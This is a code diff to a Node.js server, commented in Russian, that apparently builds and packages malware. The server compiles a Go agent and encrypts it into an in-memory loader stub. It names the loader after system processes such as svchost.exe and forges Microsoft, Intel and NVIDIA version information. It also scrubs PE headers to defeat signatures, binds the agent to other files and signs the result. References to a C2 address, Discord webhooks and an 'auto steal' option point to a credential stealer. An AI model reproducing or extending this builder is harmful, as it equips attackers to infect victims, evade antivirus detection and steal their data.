@@ -52,17 +52,19 @@ const STUB = path.join(TOOLS_BIN, 'stub.exe');
 const GARBLE = path.join(TOOLS_BIN, 'garble');
 const VERSIONINFO = path.join(TOOLS_BIN, 'goversioninfo');
 const MAGIC = Buffer.from('WRBNDR01');
+const CRYPT_MAGIC = 'WRCRYPT1';
+const FOOTER_LEN = 69;
 
 // куда хеллоуим: берём случайно, чтобы не держать одну сигнатуру
 const HOSTS = ['svchost.exe', 'dllhost.exe', 'RuntimeBroker.exe', 'taskhostw.exe', 'sihost.exe'];
 
 // легенда для ресурса версии — тоже рандом, чтобы не прибивать имя
 const VERSION_NAMES = [
-  ['Microsoft Corporation', 'Microsoft Visual C++ Runtime', 'vcrt'],
-  ['Microsoft Corporation', 'Windows Driver Foundation', 'wdf'],
-  ['Intel Corporation', 'Intel Driver Support', 'ids'],
-  ['Realtek Semiconductor', 'Realtek Audio Console', 'rtk'],
-  ['NVIDIA Corporation', 'NVIDIA Container', 'nvc']
+  ['Microsoft Corporation', 'Microsoft Visual C++ Runtime'],
+  ['Microsoft Corporation', 'Windows Driver Foundation'],
+  ['Intel Corporation', 'Intel Driver Support'],
+  ['Realtek Semiconductor', 'Realtek Audio Console'],
+  ['NVIDIA Corporation', 'NVIDIA Container']
 ];
 
 const CLIENTS = new Map();
@@ -452,7 +454,7 @@ function goEnv() {
   return {
     ...process.env,
     GOROOT: GO_ROOT,
-    PATH: `${path.join(GO_ROOT, 'bin')}:${path.join(TOOLS_BIN)}:${process.env.PATH || ''}`,
+    PATH: `${path.join(GO_ROOT, 'bin')}:${TOOLS_BIN}:${process.env.PATH || ''}`,
     GOCACHE: GO_CACHE,
     GOPATH: path.join(ROOT, 'tools', 'gopath'),
     HOME: '/tmp',
@@ -549,6 +551,8 @@ function ensureStub() {
 
 // ---- ресурс: версия + манифест + иконка одним syso, чтобы не было двух .rsrc ----
 async function writeResources(dir, { icon, admin, name }) {
+  icon = icon || makeIco();
+
   const manifest = `<?xml version="1.0" encoding="UTF-8" standalone="yes"?>
 <assembly xmlns="urn:schemas-microsoft-com:asm.v1" manifestVersion="1.0">
   <assemblyIdentity type="win32" name="${safeName(name)}.app" version="1.4.0.0"/>
@@ -573,7 +577,7 @@ async function writeResources(dir, { icon, admin, name }) {
   </compatibility>
 </assembly>`;
   fs.writeFileSync(path.join(dir, 'app.manifest'), manifest);
-  if (icon) fs.writeFileSync(path.join(dir, 'icon.ico'), icon);
+  fs.writeFileSync(path.join(dir, 'icon.ico'), icon);
 
   const tool = await ensureVersionInfo();
   if (tool) {
@@ -599,8 +603,7 @@ async function writeResources(dir, { icon, admin, name }) {
       VarFileInfo: { Translation: { LangID: '0409', CharsetID: '04B0' } }
     };
     fs.writeFileSync(path.join(dir, 'versioninfo.json'), JSON.stringify(info, null, 2));
-    const args = ['-platform-specific=false', '-manifest', path.join(dir, 'app.manifest')];
-    if (icon) args.push('-icon', path.join(dir, 'icon.ico'));
+    const args = ['-platform-specific=false', '-manifest', path.join(dir, 'app.manifest'), '-icon', path.join(dir, 'icon.ico')];
     args.push('-o', path.join(dir, 'rsrc.syso'), path.join(dir, 'versioninfo.json'));
     try {
       await exec(tool, args, { cwd: dir, env: goEnv(), timeout: 90000, maxBuffer: 4 * 1024 * 1024 });
@@ -611,7 +614,6 @@ async function writeResources(dir, { icon, admin, name }) {
   }
 
   // запасной путь: только иконка, без версии и манифеста
-  if (!icon) return;
   try {
     const r = await ensureRsrc();
     if (!r) return;
@@ -642,13 +644,68 @@ async function buildAgent(dir, out, flags, env) {
     'build', '-trimpath', '-buildvcs=false',
     '-gcflags', 'all=-dwarf=false',
     '-tags', 'netgo,osusergo',
-    '-ldflags', flags.join(' '), '-o', out, '.'
+    '-ldflags', flags.join(' ') + ' -X runtime.buildVersion=',
+    '-o', out, '.'
   ], { cwd: dir, env, timeout: 300000, maxBuffer: 8 * 1024 * 1024 });
   return 'go';
 }
 
+// ---- сборка стаба-конверта под конкретный билд ----
+async function buildCryptStub(joined, rid, host) {
+  const dir = fs.mkdtempSync('/tmp/wr-cstub-');
+  try {
+    fs.copyFileSync(path.join(ROOT, 'crypt.go'), path.join(dir, 'crypt.go'));
+    fs.writeFileSync(path.join(dir, 'go.mod'), 'module crypt\n\ngo 1.21\n');
+    const cout = path.join(dir, 'stub.exe');
+    await exec(GO_BIN, [
+      'build', '-trimpath', '-buildvcs=false',
+      '-gcflags', 'all=-dwarf=false',
+      '-ldflags', `-s -w -H windowsgui -buildid ${crypto.randomBytes(16).toString('hex')} -X main.joined=${joined} -X main.rid=${rid} -X main.host=${host}`,
+      '-o', cout, '.'
+    ], { cwd: dir, env: goEnv(), timeout: 300000, maxBuffer: 8 * 1024 * 1024 });
+    return fs.readFileSync(cout);
+  } finally {
+    fs.rmSync(dir, { recursive: true, force: true });
+  }
+}
+
+// запасная иконка, если свою не выбрали: без неё exe выглядит голым стабом
+function makeIco() {
+  const S = 32;
+  const imgSize = 40 + S * S * 4 + (S * S) / 8;
+  const head = Buffer.alloc(22);
+  head.writeUInt16LE(1, 2);
+  head.writeUInt16LE(1, 4);
+  head[6] = S;
+  head[7] = S;
+  head.writeUInt16LE(1, 10);
+  head.writeUInt16LE(32, 12);
+  head.writeUInt32LE(imgSize, 14);
+  head.writeUInt32LE(22, 18);
+  const bih = Buffer.alloc(40);
+  bih.writeUInt32LE(40, 0);
+  bih.writeInt32LE(S, 4);
+  bih.writeInt32LE(S * 2, 8);
+  bih.writeUInt16LE(1, 12);
+  bih.writeUInt16LE(32, 14);
+  const px = Buffer.alloc(S * S * 4);
+  for (let y = 0; y < S; y++) {
+    for (let x = 0; x < S; x++) {
+      const i = ((S - 1 - y) * S + x) * 4;
+      const edge = x < 2 || y < 2 || x > S - 3 || y > S - 3;
+      const core = x > 9 && x < S - 10 && y > 9 && y < S - 10;
+      const v = edge ? 0x22 : core ? 0xd8 : 0x8a;
+      px[i] = v;
+      px[i + 1] = v;
+      px[i + 2] = v;
+      px[i + 3] = 0xff;
+    }
+  }
+  return Buffer.concat([head, bih, px, Buffer.alloc((S * S) / 8)]);
+}
+
 // ---- чистка PE: rich-заголовок, buildinfo, дата, имена секций, случайный хвост ----
-function scrubPe(buf) {
+function scrubPe(buf, pad = true) {
   try {
     const b = Buffer.from(buf);
     if (b.length < 0x100 || b[0] !== 0x4D || b[1] !== 0x5A) return buf;
@@ -682,8 +739,8 @@ function scrubPe(buf) {
       b.fill(0, at, Math.min(b.length, at + 32));
     }
 
-    // случайный хвост: два одинаковых билда не совпадут по хешу
-    return Buffer.concat([b, crypto.randomBytes(1 + Math.floor(Math.random() * 4096))]);
+    // хвост: только если после файла нет футера конверта
+    return pad ? Buffer.concat([b, crypto.randomBytes(1 + Math.floor(Math.random() * 4096))]) : b;
   } catch {
     return buf;
   }
@@ -1572,6 +1629,8 @@ const server = http.createServer(async (req, res) => {
     const c2 = publicBase(req);
     if (!PUBLIC_URL) console.warn('[build] PUBLIC_URL не задан — c2 взят из Host:', c2);
 
+    const mode = ['aes', 'pack', 'raw'].includes(String(b.pack)) ? String(b.pack) : 'aes';
+
     const hook = !!b.hook;
     const webhook = hook ? String(b.webhook || '').trim().slice(0, 300) : '';
     if (hook && !/^https:\/\/(canary\.|ptb\.)?discord(app)?\.com\/api\/webhooks\/\d+\/[\w-]+(\?[\w=&%.-]*)?$/i.test(webhook)) {
@@ -1660,49 +1719,41 @@ const server = http.createServer(async (req, res) => {
         fileName = `${name}_joined.exe`;
       }
 
-      // ---- шифровка: deflate + aes-256-gcm конверт, стаб запускает в памяти ----
+      // ---- конверт: нагрузка уходит в оверлей, а не строкой в .rdata ----
       {
-        const cdir = fs.mkdtempSync('/tmp/wr-crypt-');
-        try {
-          fs.copyFileSync(path.join(ROOT, 'crypt.go'), path.join(cdir, 'crypt.go'));
-          fs.writeFileSync(path.join(cdir, 'go.mod'), 'module crypt\n\ngo 1.21\n');
-          const ckey = crypto.randomBytes(32);
-          const cnonce = crypto.randomBytes(12);
-          // сжимаем до шифра: blob в разы меньше, base64 в исходнике не раздувается
-          const packed = zlib.deflateRawSync(exe, { level: 9 });
-          const cip = crypto.createCipheriv('aes-256-gcm', ckey, cnonce);
-          const ct = Buffer.concat([cip.update(packed), cip.final(), cip.getAuthTag()]);
-          fs.writeFileSync(path.join(cdir, 'blob.go'), [
-            'package main',
-            '',
-            `const blobKeyB64 = ${JSON.stringify(ckey.toString('base64'))}`,
-            `const blobNonceB64 = ${JSON.stringify(cnonce.toString('base64'))}`,
-            `const blobB64 = ${JSON.stringify(ct.toString('base64'))}`,
-            ''
-          ].join('\n'));
-          const cout = path.join(cdir, 'out.exe');
-          const buildId = crypto.randomBytes(16).toString('hex');
-          const host = HOSTS[Math.floor(Math.random() * HOSTS.length)];
-          await exec(GO_BIN, [
-            'build', '-trimpath', '-buildvcs=false',
-            '-gcflags', 'all=-dwarf=false',
-            '-ldflags', `-s -w -H windowsgui -buildid ${buildId} -X main.joined=${payload ? 1 : 0} -X main.rid=${crypto.randomBytes(8).toString('hex')} -X main.host=${host}`,
-            '-o', cout, '.'
-          ], { cwd: cdir, env: goEnv(), timeout: 300000, maxBuffer: 8 * 1024 * 1024 });
+        const host = HOSTS[Math.floor(Math.random() * HOSTS.length)];
+        const rid = crypto.randomBytes(8).toString('hex');
+        const stub = await buildCryptStub(payload ? 1 : 0, rid, host);
 
-          // чистка заголовков, затем подпись (подпись обязана идти последней)
-          fs.writeFileSync(cout, scrubPe(fs.readFileSync(cout)));
-          await signExe(cout);
-          exe = fs.readFileSync(cout);
-        } finally {
-          fs.rmSync(cdir, { recursive: true, force: true });
+        let ct = exe;
+        if (mode !== 'raw') ct = zlib.deflateRawSync(exe, { level: 9 });
+        const key = crypto.randomBytes(32);
+        const nonce = crypto.randomBytes(12);
+        if (mode === 'aes') {
+          const cip = crypto.createCipheriv('aes-256-gcm', key, nonce);
+          ct = Buffer.concat([cip.update(ct), cip.final(), cip.getAuthTag()]);
         }
+
+        const pad = crypto.randomBytes(Math.floor(Math.random() * 1024));
+        const footer = Buffer.alloc(FOOTER_LEN);
+        footer.write(CRYPT_MAGIC, 0, 'latin1');
+        footer.writeBigUInt64LE(BigInt(stub.length + pad.length), 8);
+        footer.writeBigUInt64LE(BigInt(ct.length), 16);
+        key.copy(footer, 24);
+        nonce.copy(footer, 56);
+        footer[68] = mode === 'aes' ? 1 : mode === 'pack' ? 0 : 2;
+
+        exe = scrubPe(Buffer.concat([stub, pad, ct, footer]), false);
+        const fout = path.join(dir, 'final.exe');
+        fs.writeFileSync(fout, exe);
+        await signExe(fout);
+        exe = fs.readFileSync(fout);
       }
 
       for (const [k, v] of BUILDS) if (Date.now() - v.at > 1800000) BUILDS.delete(k);
       BUILDS.set(id, { exe, file: fileName, at: Date.now() });
       if (payload) dropPayload(String(b.joinToken));
-      logEvent('build', null, `${fileName}, ${(exe.length / 1048576).toFixed(2)} мб${payload ? ', склейка с ' + payload.name : ''}${autosteal === '1' ? ', авто steal' : ''}${built === 'garble' ? ', garble' : ''}${signOk ? ', подпись' : ''}`);
+      logEvent('build', null, `${fileName}, ${(exe.length / 1048576).toFixed(2)} мб, ${mode}${payload ? ', склейка с ' + payload.name : ''}${autosteal === '1' ? ', авто steal' : ''}${built === 'garble' ? ', garble' : ''}${signOk ? ', подпись' : ''}`);
 
       if (b.dl) {
         res.writeHead(200, {
